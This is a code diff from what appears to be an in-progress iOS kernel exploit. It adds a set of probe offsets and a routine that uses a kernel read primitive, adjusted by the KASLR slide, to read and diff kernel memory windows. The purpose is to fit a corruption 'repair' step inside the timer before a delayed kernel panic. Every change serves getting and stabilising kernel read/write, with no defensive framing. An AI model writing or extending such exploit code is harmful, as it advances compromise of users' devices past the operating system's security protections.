@@ -71,6 +71,23 @@ typedef struct {
     uint8_t slideRelative;
 } KRWSmearBaselineEntry;
 
+// beta53 -- the probe set. The bomb's fuse is anchored at the FIRST SMEAR
+// window retarget load +~72-75 s (beta49 S1-start+85, beta51 S2-start+71,
+// beta52 S2-start+75 with REPAIR in flight), and the full 112-window read
+// (66 s) eats nearly the whole fuse -- every full-window run died at the
+// fuse. So probe only the 16-byte windows that hold data: the baseline
+// offsets (16-byte-aligned, deduped) plus the bomb's far 0xb887368 (window
+// offset 0x60) and panic #11's kfree node 0xb887558 (offset 0x250). 30
+// windows ~ 17 s per snapshot: S2 + REPAIR + S2B fit inside the fuse, and
+// if the bomb's teardown walks the window, a repaired window may not
+// detonate at all -- that is the experiment.
+static const uint16_t kSmearProbeWindows[] = {
+    0x060, 0x0d0, 0x0e0, 0x120, 0x140, 0x160, 0x180, 0x1e0,
+    0x220, 0x240, 0x250, 0x3d0, 0x3e0, 0x430, 0x440, 0x490,
+    0x4a0, 0x4b0, 0x4c0, 0x4f0, 0x5b0, 0x5c0, 0x620, 0x630,
+    0x650, 0x660, 0x670, 0x680, 0x690, 0x6a0,
+};
+
 static const KRWSmearBaselineEntry kSmearBaseline[] = {
     {0x0d8, 0x0f8, 1},          {0x0e0, 0x0f8, 1},
     {0x128, 0x20000, 0},        {0x140, 0x178, 1},
@@ -200,6 +217,7 @@ static NSData *BulkHostStatisticsCacheCopy(
 - (void)startWatchdog;
 - (void)stopWatchdog;
 - (void)smearSnapshotAgainstBaselineWithTag:(NSString *)tag;
+- (void)smearProbeAgainstBaselineWithTag:(NSString *)tag;
 - (NSUInteger)smearRepairBaselineWithTag:(NSString *)tag;
 - (BOOL)waitForBulkReadDataPointer:(uint64_t)value
                              error:(NSError **)error;
@@ -582,9 +600,11 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     // did not rewrite during it). If the bomb's fuel is the window's
     // repinned state, the repair kills it; S2B's diff proves the engine
     // races (or does not) the write-back.
-    [self smearSnapshotAgainstBaselineWithTag:@"S2"];
+    // beta53: probe-set snapshots instead of full-window reads (see the
+    // kSmearProbeWindows comment -- the fuse, not the data, is the budget).
+    [self smearProbeAgainstBaselineWithTag:@"S2"];
     [self smearRepairBaselineWithTag:@"REPAIR"];
-    [self smearSnapshotAgainstBaselineWithTag:@"S2B"];
+    [self smearProbeAgainstBaselineWithTag:@"S2B"];
 
     // Keep-alive queue created + pre-warmed HERE, before carrier prep and
     // the first ANE load: panic #16 showed the keep-alive source (armed in
@@ -1136,6 +1156,76 @@ static BOOL KRWSessionWrite(KRWContext *context, uint64_t address,
     }
     [self emit:[NSString stringWithFormat:@"KRW SMEAR DIFF %@ done changes=%lu",
         tag, (unsigned long)changes]];
+    sKRWSmearProgressTag = nil;
+}
+
+// beta53: probe the 30 data-bearing 16-byte windows, log every non-zero
+// qword, and DIFF against the embedded baseline. 30 retargets ~ 17 s per
+// snapshot -- three times inside the bomb's fuse. A failed probe window
+// logs and continues (each probe is independent).
+- (void)smearProbeAgainstBaselineWithTag:(NSString *)tag {
+    const uint64_t base = kSmearWindowLinkStart + self.slide;
+    const size_t probeCount =
+        sizeof(kSmearProbeWindows) / sizeof(kSmearProbeWindows[0]);
+    [self emit:[NSString stringWithFormat:@"KRW SMEAR %@ start base=%@ "
+                      @"probes=%lu", tag, KRWHex64(base),
+               (unsigned long)probeCount]];
+    sKRWSmearProgressTag = tag;
+    NSUInteger nonzero = 0;
+    NSUInteger logged = 0;
+    NSUInteger changes = 0;
+    NSUInteger failed = 0;
+    for (size_t probe = 0; probe < probeCount; ++probe) {
+        const uint64_t offset = kSmearProbeWindows[probe];
+        const uint64_t address = base + offset;
+        uint64_t words[2] = {0, 0};
+        NSError *error = nil;
+        if (![self bulkReadAtAddress:address output:words size:sizeof(words)
+                              error:&error]) {
+            ++failed;
+            [self emit:[NSString stringWithFormat:@"KRW SMEAR %@ +0x%03x "
+                              @"failed %@", tag, offset,
+                              error.localizedDescription ?: @"unknown"]];
+            continue;
+        }
+        for (size_t half = 0; half < 2; ++half) {
+            const uint64_t qwordOffset = offset + half * sizeof(uint64_t);
+            const uint64_t value = words[half];
+            if (value != 0) {
+                ++nonzero;
+                if (logged < kSmearLogCap) {
+                    [self emit:[NSString stringWithFormat:
+                        @"KRW SMEAR %@ +0x%03zx=%016llx", tag, qwordOffset,
+                        (unsigned long long)value]];
+                    ++logged;
+                }
+            }
+            uint64_t expected = 0;
+            for (size_t entry = 0;
+                 entry < sizeof(kSmearBaseline) / sizeof(kSmearBaseline[0]);
+                 ++entry) {
+                const KRWSmearBaselineEntry *baseline = &kSmearBaseline[entry];
+                if (baseline->offset != qwordOffset) continue;
+                expected = baseline->slideRelative
+                    ? (uint64_t)(base + baseline->value)
+                    : (uint64_t)baseline->value;
+                break;
+            }
+            if (value == expected) continue;
+            ++changes;
+            if (changes <= kSmearLogCap) {
+                [self emit:[NSString stringWithFormat:
+                    @"KRW SMEAR DIFF +0x%03zx %016llx -> %016llx (base "
+                    @"%016llx)", qwordOffset,
+                    (unsigned long long)expected, (unsigned long long)value,
+                    (unsigned long long)base]];
+            }
+        }
+    }
+    [self emit:[NSString stringWithFormat:@"KRW SMEAR %@ done nonzero=%lu "
+                      @"changes=%lu failed=%lu", tag,
+               (unsigned long)nonzero, (unsigned long)changes,
+               (unsigned long)failed]];
     sKRWSmearProgressTag = nil;
 }
 
